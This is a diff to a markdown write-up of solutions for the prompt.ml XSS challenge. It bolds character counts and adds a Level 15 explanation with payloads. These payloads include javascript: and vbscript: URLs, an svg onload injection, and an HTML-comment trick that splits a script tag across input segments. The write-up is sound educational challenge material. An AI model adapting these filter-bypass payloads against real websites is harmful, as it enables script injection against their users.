@@ -235,12 +235,12 @@ function escape(input) {
 
 ### Solutions
 
-The following would be a 33 chars solution: 
+The following would be a **33 chars** solution: 
 
 ```
 javascript:prompt(1)#{"action":1}
 ```
-However, it could be shortened in Internet explorer by using vbscript, which would lead us to 29 chars solution.
+However, it could be shortened in Internet explorer by using vbscript, which would lead us to **29 chars** solution.
 
 ```
 vbscript:prompt(1)#{"action":1}
@@ -280,7 +280,7 @@ function escape(input) {
 
 ### Solutions
 
-The following is a 34 chars solution: 
+The following is a **34 chars** solution: 
 
 ```
 "><svg/a=#"onload='/*#*/prompt(1)'
@@ -618,6 +618,21 @@ function escape(input) {
 
 ## [Level 15]
 
+Like Level 7, also here the input is split into segments separated by the # char.
+
+Each segment is stripped to a maximum length of 15 chars, and warped in a `<p>` tag.
+
+The key difference is that unlike Level 7, it's not possible to use the `/*` JS comments, and quotes will be cut due to the "data-comment" attribute which is added to each segment. 
+
+A Trick we can use here, is to use HTML comments `<!--` in a `<svg>` tag to hide the "junk"
+
+```html
+<p class="comment" title=""><svg><!--" data-comment='{"id":0}'></p>
+<p class="comment" title="--><script><!--" data-comment='{"id":1}'></p>
+<p class="comment" title="-->prompt(1<!--" data-comment='{"id":2}'></p>
+<p class="comment" title="-->)</script>" data-comment='{"id":3}'></p>
+```
+
 ### Code
 ```javascript
 function escape(input) {
@@ -633,8 +648,19 @@ function escape(input) {
 }
 ```
 
-
 ### Solutions
+
+The following is a universal **57 chars** solution:
+
+```
+"><svg><!--#--><script><!--#-->prompt(1<!--#-->)</script>
+```
+
+In FF and MSIE, the closing `</script>` is not required, which leads to a **42 chars** solution:
+
+```
+"><svg><!--#--><script><!--#-->prompt(1)</
+```
 
 ### Background Info
 
@@ -684,7 +710,6 @@ function escape(input) {
 [Level 14]: http://prompt.ml/14
 [Level 15]: http://prompt.ml/15
 [Hidden Level]: http://prompt.ml/-1
-
 
 
 
